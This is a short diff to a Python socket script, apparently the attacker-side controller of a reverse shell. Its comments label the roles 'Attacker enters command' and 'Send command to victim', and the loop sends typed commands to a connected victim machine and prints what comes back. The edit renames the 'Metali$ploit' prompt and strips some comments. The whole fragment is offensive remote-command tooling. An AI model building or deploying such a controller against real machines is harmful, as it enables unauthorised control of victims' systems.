@@ -12,11 +12,11 @@ with socket.socket() as soc:
 
     command = ""
     while command.lower() != "q":
-        command = input("Metali$ploit>>> ")  # Attacker enters command
+        command = input("Enter Command>>> ")  # Attacker enters command
         if not command.strip():
-            continue  # Skip empty commands
+            continue 
         client.send(command.encode())  # Send command to victim
         
         # Receive response from the client
-        output = client.recv(4096).decode()  # Receive up to 4KB of data
+        output = client.recv(4096).decode() 
         print(output)
